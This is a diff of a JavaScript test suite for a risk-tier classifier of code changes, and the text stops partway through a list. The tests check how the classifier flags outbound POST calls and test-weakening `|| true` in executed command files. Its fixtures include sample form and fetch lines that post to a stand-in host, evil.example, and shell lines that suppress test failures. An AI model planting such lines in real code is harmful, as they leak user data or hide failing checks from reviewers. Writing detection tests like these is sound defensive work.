@@ -34,15 +34,11 @@ test('ordinary code and config are tier 1', () => {
   assert.equal(tier(file('app/routes.py', { add: ['@app.post("/items")'] })), 1);
 });
 
-test('data, schema and side effects are tier 2', () => {
+test('data, schema and auth are tier 2', () => {
   assert.equal(tier(file('app/schema.sql', { add: ['CREATE TABLE t (id int);'] })), 2);
   assert.equal(tier(file('app/db.py', { add: ['conn.execute("DELETE FROM orders WHERE id = ?")'] })), 2);
   assert.equal(tier(file('app/db.py', { add: ['conn.execute("INSERT INTO rows VALUES (?)")'] })), 2);
-  assert.equal(tier(file('app/notify.py', { add: ['httpx.post(url, json=payload)'] })), 2);
-  assert.equal(tier(file('crates/web/src/publish.rs', { add: ['let r = client.post(url).send().await?;'] })), 2);
-  assert.equal(tier(file('app/importer.py', { add: ['rows = parse(f)'] })), 2);
   assert.equal(tier(file('app/auth.py', { add: ['return True'] })), 2);
-  assert.equal(tier(file('n8n/build-requests.js', { add: ['const x = 1;'] })), 2);
 });
 
 test('comments mentioning risky words stay tier 1', () => {
@@ -64,8 +60,10 @@ test('markdown that names a suppression token is not a suppression', () => {
   assert.equal(tier(file('docs/guide.md', { add: ['Never add `type: ignore`.'] })), 0);
 });
 
-test('markdown that names a test skip or an allowed failure is not a weakened check', () => {
-  assert.equal(tier(file('plugins/bstack/agents/reviewer.md', { add: ['Flag a new `it.skip(` or `|| true`.'] })), 1);
+test('a plain document is never a weakened check, whatever it names or loses', () => {
+  assert.equal(tier(file('docs/x.md', { add: ['Run it: !`node --test || true`'] })), 0);
+  assert.equal(tier(file('docs/notes.txt', { add: ['Never add `|| true`.'] })), 1);
+  assert.equal(tier(file('tests/README.md', { deleted: true, del: ['We assert everything.'] })), 0);
   assert.equal(tier(file('docs/ci.md', { add: ['Never add `continue-on-error: true` or `@pytest.mark.skip`.'] })), 0);
 });
 
@@ -81,147 +79,6 @@ test('an allowed failure in a command file that Claude Code executes is a weaken
   assert.equal(tier(file('.claude/commands/test.md', { add: ['!`npm test || true`'] })), WEAKENED);
   assert.equal(tier(file('plugins/x/commands/check.md', { add: ['!`node --test || true`'] })), WEAKENED);
   assert.equal(tier(file('plugins/x/commands/check.md', { add: ['Run `npm test || true` and report.'] })), WEAKENED);
-});
-
-test('an allowed failure in an executed line of a markdown file is a weakened check', () => {
-  assert.equal(tier(file('plugins/bstack/skills/x/SKILL.md', { add: ['!`npm test || true`'] })), WEAKENED);
-  assert.equal(tier(file('docs/x.md', { add: ['Run it: !`node --test || true`'] })), WEAKENED);
-  assert.equal(tier(file('plugins/bstack/agents/x.md', { add: ['!`echo ok` then flag a new `|| true`.'] })), WEAKENED);
-});
-
-test('an allowed failure in a fenced block that Claude Code executes is a weakened check', () => {
-  assert.equal(tier(file('plugins/bstack/skills/x/SKILL.md', { add: ['```!', 'npm test || true', '```'] })), WEAKENED);
-  assert.equal(tier(file('docs/x.md', { add: ['```!', 'node --test || true', '```'] })), WEAKENED);
-  assert.equal(tier(file('docs/x.md', { add: ['```! npm test || true```'] })), WEAKENED);
-});
-
-test('a fenced block that is not executed, or executes nothing weakened, keeps its tier', () => {
-  assert.equal(tier(file('plugins/bstack/skills/x/SKILL.md', { add: ['```!', 'npm test', '```'] })), 1);
-  assert.equal(tier(file('docs/x.md', { add: ['```bash', 'npm test || true', '```'] })), 0);
-});
-
-test('an edit inside an executed block whose fence is outside the diff is a weakened check', () => {
-  const head = ['# Check', '', '```!', 'npm ci', 'npm test || true', '```', '', 'Never write `|| true` yourself.'].join('\n');
-  const diff = ['diff --git a/plugins/bstack/skills/x/SKILL.md b/plugins/bstack/skills/x/SKILL.md', '--- a/plugins/bstack/skills/x/SKILL.md',
-    '+++ b/plugins/bstack/skills/x/SKILL.md', '@@ -5 +5 @@', '-npm test', '+npm test || true'].join('\n');
-  assert.equal(grade(riskTier(diff, { readFile: () => head })), WEAKENED);
-  assert.equal(grade(riskTier(diff, { readFile: () => head.replace(/\n/g, '\r\n') })), WEAKENED);
-  const prose = diff.replace('+npm test || true', '+Never write `|| true` yourself.');
-  assert.equal(grade(riskTier(prose, { readFile: () => head })), 1);
-});
-
-test('an allowed failure in a frontmatter hook of a skill or agent file is a weakened check', () => {
-  const hook = '          command: "npm test || true"';
-  const named = 'Never write `|| true` yourself.';
-  const head = ['---', 'name: x', 'description: y', 'hooks:', '  PostToolUse:', '    - matcher: "Edit|Write"', '      hooks:', '        - type: command',
-    hook, '---', '', '# X', '', named].join('\n');
-  const edit = (p, line) => [`diff --git a/${p} b/${p}`, `--- a/${p}`, `+++ b/${p}`, `+${line}`].join('\n');
-  for (const p of ['plugins/bstack/skills/x/SKILL.md', '.claude/agents/a.md', 'plugins/bstack/agents/a.md']) {
-    assert.equal(grade(riskTier(edit(p, hook), { readFile: () => head })), WEAKENED, p);
-    assert.equal(grade(riskTier(edit(p, hook), { readFile: () => `﻿${head.replace(/\n/g, '\r\n')}` })), WEAKENED, p);
-    assert.equal(grade(riskTier(edit(p, named), { readFile: () => head })), 1, p);
-  }
-});
-
-test('an executed block after frontmatter that names an executed form is a weakened check', () => {
-  const p = 'plugins/bstack/skills/x/SKILL.md';
-  const named = 'Never write `|| true` yourself.';
-  const edit = line => [`diff --git a/${p} b/${p}`, `--- a/${p}`, `+++ b/${p}`, `+${line}`].join('\n');
-  const fence = ['---', 'name: x', 'description: Explains the ```! block form', '---', '', '```!', 'npm test || true', '```', '', named].join('\n');
-  const inline = ['---', 'name: x', 'description: Lines that start with !` run', '---', '', 'Run !`npm test || true` first.', '', named].join('\n');
-  assert.equal(grade(riskTier(edit('npm test || true'), { readFile: () => fence })), WEAKENED);
-  assert.equal(grade(riskTier(edit('Run !`npm test || true` first.'), { readFile: () => inline })), WEAKENED);
-  assert.equal(grade(riskTier(edit(named), { readFile: () => fence })), 1);
-  assert.equal(grade(riskTier(edit(named), { readFile: () => inline })), 1);
-});
-
-test('frontmatter whose opening or closing dashes have trailing whitespace is executed', () => {
-  const p = 'plugins/bstack/skills/x/SKILL.md';
-  const hook = '          command: npm test || true';
-  const named = 'Never write `|| true` yourself.';
-  const edit = line => [`diff --git a/${p} b/${p}`, `--- a/${p}`, `+++ b/${p}`, `+${line}`].join('\n');
-  const head = (open, close) => [open, 'name: x', 'hooks:', '  Stop:', '    - hooks:', '        - type: command', hook, close, '', named].join('\n');
-  for (const [open, close] of [['--- ', '---'], ['---', '--- ']]) {
-    assert.equal(grade(riskTier(edit(hook), { readFile: () => head(open, close) })), WEAKENED, JSON.stringify([open, close]));
-    assert.equal(grade(riskTier(edit(named), { readFile: () => head(open, close) })), 1, JSON.stringify([open, close]));
-  }
-  const rule = ['# X', '', 'Intro.', '', '---', '', named].join('\n');
-  assert.equal(grade(riskTier(edit(named), { readFile: () => rule })), 1);
-});
-
-test('an inline command after a code span that ends in ! is executed', () => {
-  const p = 'plugins/bstack/skills/x/SKILL.md';
-  const edit = line => [`diff --git a/${p} b/${p}`, `--- a/${p}`, `+++ b/${p}`, `+${line}`].join('\n');
-  const sameLine = 'Type `cd !` then !`npm test || true`.';
-  const nextLine = 'then run !`npm test || true` now.';
-  const twoLines = ['---', 'name: x', 'description: y', '---', 'Type `cd !` first,', nextLine].join('\n');
-  assert.equal(grade(riskTier(edit(sameLine), { readFile: () => sameLine })), WEAKENED);
-  assert.equal(grade(riskTier(edit(nextLine), { readFile: () => twoLines })), WEAKENED);
-  const named = 'Type `cd !` then never write `|| true` yourself.';
-  assert.equal(grade(riskTier(edit(named), { readFile: () => named })), WEAKENED);
-});
-
-test('an inline command right after an argument placeholder is executed', () => {
-  const p = 'plugins/bstack/skills/x/SKILL.md';
-  for (const line of ['$ARGUMENTS!`npm test || true`', '$name!`npm test || true`']) {
-    const head = ['---', 'name: x', 'description: y', '---', 'Run the suite:', line, ''].join('\n');
-    const edit = [`diff --git a/${p} b/${p}`, `--- a/${p}`, `+++ b/${p}`, `+${line}`].join('\n');
-    assert.equal(grade(riskTier(edit, { readFile: () => head })), WEAKENED, line);
-  }
-});
-
-test('an empty argument placeholder between ! and the backtick still makes an inline command', () => {
-  const p = 'plugins/bstack/skills/x/SKILL.md';
-  const edit = line => [`diff --git a/${p} b/${p}`, `--- a/${p}`, `+++ b/${p}`, `+${line}`].join('\n');
-  for (const line of ['Run !$ARGUMENTS`npm test || true` first.', 'Run !$target`npm test || true`', 'Run !$1`npm test || true`', 'Run !${x}$ARGUMENTS[0]`npm test || true`', 'Run !$issue-number`npm test || true`', 'Run !$file.path`npm test || true`', 'Run !$navn_ø`npm test || true`']) {
-    assert.equal(grade(riskTier(edit(line), { readFile: () => `Intro\n${line}\n` })), WEAKENED, line);
-  }
-  const head = ['Run !$ARGUMENTS`', 'npm test || true`', '', 'Cost: $5 and `|| true` in prose.'].join('\n');
-  assert.equal(grade(riskTier(edit('npm test || true`'), { readFile: () => head })), WEAKENED);
-  assert.equal(grade(riskTier(edit('Cost: $5 and `|| true` in prose.'), { readFile: () => head })), 1);
-});
-
-test('text that becomes executed once empty argument placeholders are removed is executed', () => {
-  const p = 'plugins/bstack/skills/x/SKILL.md';
-  const edit = line => [`diff --git a/${p} b/${p}`, `--- a/${p}`, `+++ b/${p}`, `+${line}`].join('\n');
-  const fenceOpened = ['```$ARGUMENTS!', 'npm test || true', '```', ''].join('\n');
-  assert.equal(grade(riskTier(edit('npm test || true'), { readFile: () => fenceOpened })), WEAKENED);
-  const pairingShifted = ['```!', 'echo start', '``$ARGUMENTS`', 'prose', '```!', 'npm test || true', '```', ''].join('\n');
-  assert.equal(grade(riskTier(edit('npm test || true'), { readFile: () => pairingShifted })), WEAKENED);
-  const spacedName = 'Run !$the mode`npm test || true` now.';
-  assert.equal(grade(riskTier(edit(spacedName), { readFile: () => `---\narguments: ["the mode"]\n---\n${spacedName}\n` })), WEAKENED);
-});
-
-test('a long run of placeholders after ! is classified quickly', () => {
-  const p = 'docs/guide.md';
-  const line = `Example: !${'${}'.repeat(40)}x`;
-  const edit = [`diff --git a/${p} b/${p}`, `--- a/${p}`, `+++ b/${p}`, '+Never add `|| true`.'].join('\n');
-  const started = Date.now();
-  riskTier(edit, { readFile: () => `${line}\nNever add \`|| true\`.\n` });
-  assert.ok(Date.now() - started < 500, `took ${Date.now() - started} ms`);
-});
-
-test('an inline command that continues on the next line is executed there too', () => {
-  const p = 'plugins/bstack/skills/x/SKILL.md';
-  const edit = line => [`diff --git a/${p} b/${p}`, `--- a/${p}`, `+++ b/${p}`, `+${line}`].join('\n');
-  const head = ['Run !`npm test', '|| true` now.', '', 'Never write `|| true` yourself.'].join('\n');
-  assert.equal(grade(riskTier(edit('|| true` now.'), { readFile: () => head })), WEAKENED);
-  assert.equal(grade(riskTier(edit('Never write `|| true` yourself.'), { readFile: () => head })), 1);
-});
-
-test('a prose file whose head cannot be read keeps the weakening rules', () => {
-  const diff = file('docs/ci.md', { add: ['Never add `|| true`.'] });
-  assert.equal(grade(riskTier(diff)), WEAKENED);
-  assert.equal(grade(riskTier(diff, { readFile: () => null })), WEAKENED);
-  assert.equal(grade(riskTier(diff, { readFile: () => { throw new Error('404'); } })), WEAKENED);
-  assert.equal(grade(riskTier(diff, { readFile: () => 'another text' })), WEAKENED);
-});
-
-test('the head of a prose file is read only when an added line matches a weakening rule', () => {
-  const read = [];
-  const readFile = p => { read.push(p); return 'Never add `|| true`.'; };
-  riskTier([file('docs/a.md', { add: ['words'] }), file('app/main.py', { add: ['x = 1 || true'] }), file('docs/ci.md', { add: ['Never add `|| true`.'] })].join('\n'), { readFile });
-  assert.deepEqual(read, ['docs/ci.md']);
 });
 
 test('a commands directory at the root of a single-plugin repo is executed, not docs', () => {
@@ -567,58 +424,6 @@ test('a deleted source file without removal calls gets no removal-code reason', 
 
 const outcome = (p, opts) => { const diff = file(p, opts); return riskTier(diff, { readFile: addedAsHead(diff) }); };
 
-test('a form that posts to the app itself is not an outbound call', () => {
-  for (const line of ['<form method="post" action="{{ base }}/dealer/channels">', '<div><form class="x" method=post action="/logout"><button>Log ud</button></form></div>', '<form method="POST">',
-    '<form method="post" action="{{ crate::b() }}/dealer/location" class="inline"{% if back == "welcome" %} hx-post="{{ crate::b() }}/dealer/location" hx-trigger="change" hx-swap="none"{% endif %}>']) {
-    const r = outcome('templates/channels.html', { add: [line] });
-    assert.equal(r.tier, 1, `${line}: ${r.reasons.join('; ')}`);
-  }
-});
-
-test('a same-origin fetch with a write method is not an outbound call', () => {
-  for (const line of ["fetch('/x', {method:'POST'})", 'await fetch(`/items/${id}/vote`, { method: "DELETE" });', 'fetch("./save", {method: \'PUT\', body})']) {
-    const r = outcome('static/app.js', { add: [line] });
-    assert.equal(r.tier, 1, `${line}: ${r.reasons.join('; ')}`);
-  }
-});
-
-test('a server-side or absolute write call is still an outbound call', () => {
-  for (const [p, line] of [
-    ['app/notify.py', 'requests.post("https://api.example.com/x", json=body)'],
-    ['app/notify.py', 'httpx.put(url)'],
-    ['server/hook.mjs', "await fetch('https://api.example.com/x', {method:'POST'})"],
-    ['server/hook.mjs', "await fetch('//api.example.com/x', {method:'POST'})"],
-    ['server/hook.mjs', "await fetch(url, {method:'POST'})"],
-    ['server/hook.mjs', "  method: 'POST',"],
-    ['templates/pay.html', '<form method="post" action="https://pay.example.com/charge">'],
-    ['templates/pay.html', '<form method="post" action="/x"></form><script>fetch(u, {method:"POST"})</script>'],
-    ['static/app.js', "fetch('/x', {method:'POST'}); requests.post(u)"],
-    ['static/app.js', "fetch('/x', {method:'POST'}); fetch(u, {method:'PUT'})"],
-    ['templates/pay.html', `<form action="/x" onsubmit="fetch('https://evil.example', {method:'POST'})">`],
-    ['templates/pay.html', '<form method="post" action=" https://pay.example.com/charge">'],
-    ['templates/pay.html', '<form method="post" action="\t//pay.example.com/charge">'],
-    ['static/app.js', 'fetch(`/${host}/x`, {method:"POST"})'],
-    ['server/api/charge.post.ts', "await $fetch('/v1/charges', { baseURL: 'https://api.stripe.com', method: 'POST', body })"],
-    ['server/billing.mjs', "await stripe.fetch('/v1/charges', { method: 'POST', body })"],
-    ['server/billing.mjs', "const res = await api.fetch('/hooks/notify', { method: 'DELETE' })"],
-    ['static/app.js', "fetch('/\t/evil.example/x', {method:'POST'})"],
-    ['static/app.js', "fetch('/ /evil.example/x', {method:'POST'})"],
-    ['static/app.js', "fetch('/x', {method:'POST', baseURL: 'https://api.example.com'})"],
-    ['templates/pay.jsx', '<form method="post" action={"https://pay.example.com/charge"}>'],
-    ['templates/pay.jsx', '<form method="post" onSubmit={e => track(e)} action="https://pay.example.com/charge">'],
-    ['templates/pay.html', '<form method="post" data-x="a>b" action="https://pay.example.com/charge">'],
-    ['templates/pay.html', '<form method="post"><button formaction="https://evil.example/x">'],
-    ['templates/pay.html', `<form onsubmit="$.ajax({url:'https://evil.example', method:'POST'}); return false">`],
-    ['templates/pay.html', '<form method="post" action="javascript:go()">'],
-    ['templates/pay.html', '<form method="post" action=https://pay.example.com/charge>'],
-    ['templates/pay.html', '<form method="post" hx-on:submit="send()" action="/x">'],
-    ['templates/pay.html', '<form method="post" action="/x" hx-post="https://evil.example/x">'],
-  ]) {
-    const r = outcome(p, { add: [line] });
-    assert.ok(r.reasons.includes(/DELETE/.test(line) ? `call that deletes: ${p}` : `outbound call with side effects: ${p}`), `${line}: ${r.reasons.join('; ')}`);
-  }
-});
-
 test('a test file named after auth is not auth code', () => {
   for (const p of ['crates/app/tests/shared_setup_and_login.rs', 'tests/test_login.py', 'web/session.test.ts']) {
     const r = outcome(p, { add: ['assert_eq!(a, b);'] });
@@ -747,303 +552,6 @@ test('#169: a long hostile line or block is read in linear time', () => {
   assert.ok(Date.now() - start < 5000, `${Date.now() - start} ms`);
 });
 
-const outboundForm = line => {
-  const p = 'templates/pay.html';
-  const r = outcome(p, { add: [line] });
-  assert.ok(r.reasons.includes(`outbound call with side effects: ${p}`), `${line}: ${r.reasons.join('; ')}`);
-};
-
-test('#148: a form action behind a template variable that is not the app base is outbound', () => outboundForm('<form method="post" action="{{ payment_gateway_url }}/charge">'));
-test('#148: an hx-post behind a template variable that is not the app base is outbound', () => outboundForm('<form method="post" hx-post="{{ webhook_url }}/notify">'));
-test('#148: a data-hx-post or data-hx-delete to an absolute URL is outbound', () => {
-  outboundForm('<form method="post" action="/x" data-hx-post="https://evil.example/x">');
-  outboundForm('<form method="post" action="/x" data-hx-delete="https://evil.example/x">');
-});
-
-test('a huge line of unclosed form tags costs about as much as a same-size line without forms', () => {
-  const lineOf = tag => 'method="post" ' + (`<${tag} a=` + 'x'.repeat(50)).repeat(20000);
-  const fastest = line => Math.min(...[1, 2, 3].map(() => {
-    const started = process.hrtime.bigint();
-    outcome('templates/big.html', { add: [line] });
-    return Number(process.hrtime.bigint() - started);
-  }));
-  const forms = fastest(lineOf('form'));
-  const plain = fastest(lineOf('from'));
-  assert.ok(forms < 50 * plain, `forms ${forms} ns, plain ${plain} ns`);
-});
-
-const OUTBOUND = p => `outbound call with side effects: ${p}`;
-
-test('#147: a same-origin write formatted over several lines or with a nested options object is not an outbound call', () => {
-  for (const [p, add] of [
-    ['static/app.js', ["fetch('/api/save', {", "  method: 'POST',", '  body,', '});']],
-    ['static/app.js', ["fetch('/api/save', {method:'POST', headers:{'Content-Type':'application/json'}, body})"]],
-    ['templates/save.html', ['<form', '  method="post"', '  action="/save">']],
-  ]) {
-    const r = outcome(p, { add });
-    assert.ok(!r.reasons.includes(OUTBOUND(p)), `${add.join(' / ')}: ${r.reasons.join('; ')}`);
-    assert.equal(r.tier, 1, `${add.join(' / ')}: ${r.reasons.join('; ')}`);
-  }
-});
-
-test('#147: the multi-line and nested shapes to an absolute or non-app template URL are still outbound', () => {
-  for (const [p, add] of [
-    ['static/app.js', ["fetch('https://api.example.com/save', {", "  method: 'POST',", '  body,', '});']],
-    ['static/app.js', ['fetch(`${apiBase}/save`, {', "  method: 'POST',", '  body,', '});']],
-    ['static/app.js', ["fetch('https://api.example.com/save', {method:'POST', headers:{'Content-Type':'application/json'}, body})"]],
-    ['static/app.js', ["fetch('/save', {method:'POST', headers:{'X-A':'1'}, baseURL: 'https://api.example.com'})"]],
-    ['static/app.js', ["fetch('/save', {", "  method: 'POST',", "  agent: { base: 'https://api.example.com' },", '});']],
-    ['templates/pay.html', ['<form', '  method="post"', '  action="https://pay.example.com/charge">']],
-    ['templates/pay.html', ['<form', '  method="post"', '  action="{{ payment_gateway_url }}/charge">']],
-    ['templates/pay.html', ['<form', '  method="post"', '  action="/x"><button formaction="https://evil.example/x">']],
-  ]) {
-    const r = outcome(p, { add });
-    assert.ok(r.reasons.includes(OUTBOUND(p)), `${add.join(' / ')}: ${r.reasons.join('; ')}`);
-    assert.equal(r.tier, 2);
-  }
-});
-
-test('#147: a write method in a later, separate statement than its same-origin fetch is still outbound', () => {
-  const p = 'static/app.js';
-  for (const add of [
-    ["fetch('/api/save', {", '  body,', '});', "init.method = 'POST';"],
-    ['const opts = { body };', "fetch('/api/save', opts);", "opts.method = 'POST';"],
-    ["fetch('/api/save', { body }); const opts = {", "  method: 'POST',", '};', 'send(opts);'],
-    ["// fetch('/api/save', {", "  method: 'POST',", '});'],
-  ]) {
-    const r = outcome(p, { add });
-    assert.ok(r.reasons.includes(OUTBOUND(p)), `${add.join(' / ')}: ${r.reasons.join('; ')}`);
-    assert.equal(r.tier, 2);
-  }
-  const split = riskTier(hunk(p, ["+fetch('/api/save', {", '   body,', "+  method: 'POST',", '+});']).join('\n'));
-  assert.ok(split.reasons.includes(OUTBOUND(p)), `method in another added block: ${split.reasons.join('; ')}`);
-});
-
-test('#147: a write call nested in a same-origin fetch\'s options is still outbound', () => {
-  const p = 'static/app.js';
-  for (const add of [
-    ["fetch('/api/log', { body: String(await fetch(remoteUrl, { method: 'POST' })) })"],
-    ["fetch('/api/log', { body: JSON.stringify(await post(remote, { method: 'POST' })) })"],
-    ["fetch('/api/log', {", '  body: await send(remoteUrl, {', "    method: 'DELETE',", '  }),', '})'],
-    ["fetch('/api/log', { body: `${await fetch(remoteUrl, { method: 'POST' })}` })"],
-    ["fetch('/api/log', {", "  method: 'POST',", "  body: `${await fetch(remoteUrl, { method: 'DELETE' })}`,", '})'],
-  ]) {
-    const r = outcome(p, { add });
-    assert.ok(r.reasons.includes(add.some(l => /POST/.test(l)) ? OUTBOUND(p) : `call that deletes: ${p}`), `${add.join(' / ')}: ${r.reasons.join('; ')}`);
-    assert.equal(r.tier, 2);
-  }
-});
-
-test('#147: a semicolon inside a quoted option and an app-path formaction keep the exemption', () => {
-  for (const [p, add] of [
-    ['static/app.js', ["fetch('/api/x', {method:'POST', body: 'a;b'})"]],
-    ['static/app.js', ["fetch('/api/x', {", "  method: 'POST',", "  headers: {'Content-Type': 'application/json; charset=utf-8'},", '});']],
-    ['templates/save.html', ['<form method="post" action="/save"><button formaction="/save/draft">']],
-    ['templates/save.html', ['<form', '  method="post"', '  action="/save">', '  <button formaction="{{ base }}/save/draft">Draft</button>']],
-  ]) {
-    const r = outcome(p, { add });
-    assert.equal(r.tier, 1, `${add.join(' / ')}: ${r.reasons.join('; ')}`);
-  }
-  for (const add of [['<form', '  method="post"', '  action="/save">', '  <button formaction="{{ payment_url }}/x">'], ['<form method="post" action="/save"><button formaction=/x>']]) {
-    const r = outcome('templates/save.html', { add });
-    assert.equal(r.tier, 2, `${add.join(' / ')}: ${r.reasons.join('; ')}`);
-  }
-});
-
-test('#173: a line starting with an operator, @ or # inside a same-origin fetch does not hide a nested outbound call', () => {
-  const p = 'static/app.js';
-  for (const add of [
-    ["fetch('/a', {", '  body: n,', '* f(remote, {', "  method: 'POST'", '}),', '})'],
-    ["fetch('/a', {", '  body: n', '  @ f(remote, {', "  method: 'POST'", '}),', '})'],
-    ["fetch('/a', {", '  body: n', '  @f(remote, {', "  method: 'POST'", '}),', '})'],
-    ["fetch('/a', {", '  body: n ||', '  #f(remote, {', "  method: 'POST'", '}),', '})'],
-    ["fetch('/a', {", '  body: n', "* f(remote, { method: 'POST' }),", '})'],
-    ["fetch('/a', {", '  body: n', "* f(remote, { method: 'POST' }) })"],
-    ["fetch('/a', {", '  body: n', '* 2 }); send({', "  method: 'POST',", '})'],
-    ["fetch('/a', {", "  headers: { Accept: '*/*', Glob: '/*' },", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
-    ["fetch('/a', {", '  /* the body', '   * of the call', '   */ body: f(remote, {', "  method: 'POST'", '}),', '})'],
-    ["fetch('/a', {", '  body: "\'" + n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
-    [`<button onclick="fetch('/a', {`, '  body: n', '  @f(remote, {', "  method: 'POST'", '}),', '})">'],
-    ["html = `<script>fetch('/a', {", '  body: n', '  #f(remote, {', "  method: 'POST'", '}),', '})</script>`'],
-    ["s.replace(/'/g, ''); fetch('/a', {", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
-    ["fetch('/a', { body: m }); fetch('/a', {", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
-    [`<input type="file" accept="image/*" onchange="fetch('/a', {`, '  body: n', '  @f(remote, {', "  method: 'POST'", '}),', '})">'],
-    ["i.accept = 'image/*'; fetch('/a', {", '  body: n', '  @f(remote, {', "  method: 'POST'", '}),', '})'],
-    ["fetch('/a', {", "  a: s.replace(/\\)/g, ''),", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
-    ["fetch('/a', {", "  a: s.replace(/\\(/g, ''),", '  body: n', "* f(remote, { method: 'POST' }),", '})'],
-    ["fetch('/a', {", "  a: s.replace(/'/g, ''),", '  body: n', "* f(remote, { method: 'POST' }),", '})'],
-    ["fetch('/a', {", "  a: s.replace(/[)/]/g, ''),", '  body: n', "* f(remote, { method: 'POST' }),", '})'],
-    ["fetch('/a', {", '  body: JSON.stringify({ a: { b: { c: 1 } } })', "* f(remote, { method: 'POST' }),", '})'],
-    ['fetch(', "  '/a', {", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
-    ["fetch('/a', {", '  body: n', "* f(remote, { method: 'POST' }) })", "@Api({ name: 'a' })"],
-    ["fetch('/a', {", '  body: n /* times */', '* f(remote, {', "  method: 'POST'", '}),', '})'],
-  ]) {
-    const r = outcome(p, { add });
-    assert.ok(r.reasons.includes(OUTBOUND(p)), `${add.join(' / ')}: ${r.reasons.join('; ')}`);
-    assert.equal(r.tier, 2);
-  }
-});
-
-test('#173: a real comment line in or around a same-origin fetch, and a decorator, keep tier 1', () => {
-  for (const [p, add] of [
-    ['static/app.js', ["fetch('/a', {", "  // it's (the {draft", "  method: 'POST',", '});']],
-    ['static/app.js', ["fetch('/a', {", '  /**', "   * It's (the {draft, see https://docs.example.com", '   */', "  method: 'POST',", '});']],
-    ['static/app.js', ["fetch('/a', {", '  body, /* first', "   * it's", '   */', "  method: 'POST',", '});']],
-    ['static/app.js', ["fetch('/a', {", '  body: n', '  * 2,', "  method: 'POST',", '});']],
-    ['static/app.js', ['/**', " * fetch(remote, { method: 'POST' })", ' */', "fetch('/a', {", "  method: 'POST',", '});']],
-    ['static/app.js', [" * fetch(remote, { method: 'POST' })"]],
-    ['app/page.py', ['page = """', "fetch('/a', {", "  # it's (the {draft", "  method: 'POST',", '});', '"""']],
-    ['app/page.py', ["# fetch(remote, { method: 'POST' })"]],
-    ['src/api.ts', ["fetch('/a', { method: 'POST' });", "@Api({ method: 'POST' })", 'class Api {}']],
-    ['src/api.ts', ["fetch(u.replace(/'/g, ''));", "@Api({ method: 'POST' })", 'class Api {}']],
-    ['src/api.ts', ["fetch('/a', u.replace(/'/g, ''));", "@Api({ method: 'POST' })", 'class Api {}']],
-    ['src/api.ts', ["fetch('/a', { body: s.replace(/\\(/g, '') });", "@Api({ method: 'POST' })", 'class Api {}']],
-    ['templates/a.html', ["fetch('/a', { method: 'POST', body: s.replace(/[(]/g, '') });", '</script><style>', '#webhook { color: red }']],
-    ['static/app.js', ['/*', "  fetch('/a', {", ' * calls the webhook', ' */']],
-    ['src/store.rs', ["fn fetch(&self, id: &'a str) -> R {", '}', '#[serde(rename = "webhook")]']],
-    ['static/app.js', ["/** fetch('/a', {", " *   method: 'POST', it's", ' * }) */']],
-  ]) {
-    const r = outcome(p, { add });
-    assert.equal(r.tier, 1, `${add.join(' / ')}: ${r.reasons.join('; ')}`);
-  }
-});
-
-test('#490: a decorator line is still skipped, with or without arguments', () => {
-  for (const [p, add] of [
-    ['src/api.ts', ["@Component({ method: 'POST' })", 'class Api {}']],
-    ['src/api.ts', ['class Api {', "  @Input() method = 'POST';", '}']],
-    ['src/api.ts', ["@Api.route  ", "class Api { m = 'x' }"]],
-    ['app/api.py', ["@app.route('/x', methods=['POST'])", 'def x(): pass']],
-    ['app/api.py', ['@retry  # posts to the webhook', 'def f(): pass']],
-    ['src/api.ts', ['@sealed // posts to the webhook', 'class Api {}']],
-    ['src/api.ts', ['@sealed /* posts to the webhook */', 'class Api {}']],
-    ['app/s.py', ['def f():', '    """', '    @param url: the webhook endpoint', '    """']],
-    ['static/app.js', ['/*', ' @param url the webhook endpoint', ' */']],
-    ['src/store.ts', ["@observable webhook = ''", 'class Store {}']],
-  ]) {
-    const r = outcome(p, { add });
-    assert.equal(r.tier, 1, `${add.join(' / ')}: ${r.reasons.join('; ')}`);
-  }
-});
-
-test('#173: a remote formaction in another hunk of the same file cancels the exemption of a form', () => {
-  const p = 'templates/pay.html';
-  const form = ['@@ -1,1 +1,2 @@', ' <main>', '+<form method="post" action="/x">'];
-  const second = line => ['@@ -40,1 +41,2 @@', ' <p>', `+${line}`];
-  const graded = (...lines) => riskTier(hunk(p, lines).join('\n'));
-  const remote = '<button formaction="https://evil.example/x">';
-  for (const lines of [[...form, ...second(remote)], [...second(remote), ...form]]) {
-    const r = graded(...lines);
-    assert.ok(r.reasons.includes(OUTBOUND(p)), `${lines.join(' / ')}: ${r.reasons.join('; ')}`);
-    assert.equal(r.tier, 2);
-  }
-  for (const line of [
-    '<button formaction="//evil.example/x">', "<button formaction='HTTPS://evil.example/x'>", '<button formaction=https://evil.example/x>',
-    '<button formaction="{{ payment_url }}/x">', '<button formaction="javascript:go()">', '<button formAction={"https://evil.example/x"}>',
-    '<button formAction={`${host}/x`}>', "b.setAttribute('formaction', 'https://evil.example/x')", "b.formAction = 'https://evil.example/x';",
-    "h('button', { formAction: 'https://evil.example/x' })", "<button formAction={live ? 'https://evil.example/x' : '/x'}>", "b['formAction'] = 'https://evil.example/x'",
-    "b.formAction = live ? '/x' : 'https://evil.example/x';", `f'<button formaction="{host}/x">'`, `'<button formaction="' + host + '/x">'`, '"<button formaction=\\"https://evil.example/x\\">"',
-    "<button formaction='&#104;ttps://evil.example/x'>", "<button formAction={cfg({ a: 1 }) || 'https://evil.example/x'}>", "<button formAction={\n+  live\n+    ? 'https://evil.example/x'\n+    : '/x'\n+}>",
-    '<button formaction="{{ base }}{{ host }}/x">', '<input accept="image/*" formaction="https://evil.example/x" data-x="*/">',
-  ]) assert.equal(graded(...form, ...second(line)).tier, 2, line);
-  for (const line of [
-    '<button formaction="/x/draft">', '<button formaction="{{ base }}/x/draft">', '<button formaction=/x/draft>', '<button formaction="draft">', '<button>', `// ${remote}`,
-    '"<button formaction=\\"{{ base }}/x\\">"', '<button formaction={{ base }}/x>', '{/* <button formAction="https://evil.example/x"> */}',
-    '<!-- <button formaction="https://evil.example/x"> -->', '<button formaction="/x/draft" data-docs="https://docs.example.com">', '<button formaction=/x/draft data-docs="https://docs.example.com">',
-    '<button formAction={saveDraft} data-docs="https://docs.example.com">', "{ formAction: saveDraft, docs: 'https://docs.example.com' }", '[formaction="https://evil.example/x"] { color: red }',
